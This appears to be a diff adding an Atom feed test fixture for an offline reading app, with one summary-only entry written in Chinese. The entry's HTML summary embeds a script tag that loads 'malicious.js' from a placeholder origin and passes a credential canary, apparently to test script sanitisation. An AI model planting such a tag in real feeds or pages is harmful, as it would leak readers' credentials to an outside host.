@@ -1,0 +1,16 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<feed xmlns="http://www.w3.org/2005/Atom">
+  <title>本地 Atom · 仅摘要</title>
+  <id>urn:feedloom:offline-reading:atom</id>
+  <link href="https://notes.example.com/"/>
+  <updated>2026-12-23T08:00:00Z</updated>
+  <entry>
+    <title>仅有摘要的文章：不是全文（已明确标注）</title>
+    <id>urn:feedloom:offline-reading:summary</id>
+    <link href="https://notes.example.com/summary"/>
+    <author><name>摘要作者 · 陈</name></author>
+    <published>2026-12-23T08:00:00Z</published>
+    <updated>2026-12-23T08:00:00Z</updated>
+    <summary type="html"><![CDATA[<p>仅保存的订阅摘要：这是可读内容，但不是全文。</p><script src="__FEED_ORIGIN__/malicious.js?credential=__CREDENTIAL_CANARY__"></script>]]></summary>
+  </entry>
+</feed>
